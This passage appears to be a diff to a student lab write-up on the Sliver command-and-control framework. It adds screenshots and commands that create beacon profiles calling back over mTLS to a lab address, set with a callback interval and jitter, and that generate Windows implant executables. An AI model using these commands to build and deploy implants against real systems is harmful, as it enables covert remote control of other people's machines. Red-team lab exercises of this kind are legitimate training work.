@@ -72,9 +72,36 @@ Breakdown of the options (from the google doc):
 - arch: the architecture used by our targeted system
 - windows-session: the name of our new profile (it could be anything of your choice)
 
+![image](https://github.com/user-attachments/assets/3206b0eb-bde4-4f9f-8eed-750a8920d333)
+
+
 Next we need to make the beacon profile which is done by entering `profiles new beacon --mtls 192.168.1.10 --format exe --seconds 5 --jitter 3 --os windows --arch amd64 windows-beacon`
 
 Breakdown of the new options (from the google doc):
 - seconds: duration to connect back to the C2
 - jitter: randomize the call back to home
 - windows-beacon: the name used for this profile (it could be anything of your choice)
+
+![image](https://github.com/user-attachments/assets/22e6fd98-9b92-4ab1-92ea-fa08d29aec97)
+
+We can ensure these went through properly by using the `profiles` command. This should present you with all the profiles.
+
+Deliverable 2.1:
+
+![image](https://github.com/user-attachments/assets/48f02503-919a-444f-9aae-b9e959fbc35d)
+
+We can generate a beacon implant by using these 2 commands:
+
+```
+profiles generate --save ~/Public/imp1.exe windows-session
+profiles generate --save ~/Public/beacon1.exe windows-beacon
+```
+note: I accidentally named my profile "windowws-session" (2 W's) instead of "widows-session" (1 W's) this doesn't cause issues but the commands might be different from what's shown in the pictures.
+
+![image](https://github.com/user-attachments/assets/3582407b-9e0a-46a3-b409-b79580f5144b)
+
+![image](https://github.com/user-attachments/assets/9c8983c1-0d7c-480a-b4de-1359e7681962)
+
+Deliverable 2.2:
+
+![image](https://github.com/user-attachments/assets/81a7680a-56dd-49cd-bd09-90c848b8a693)
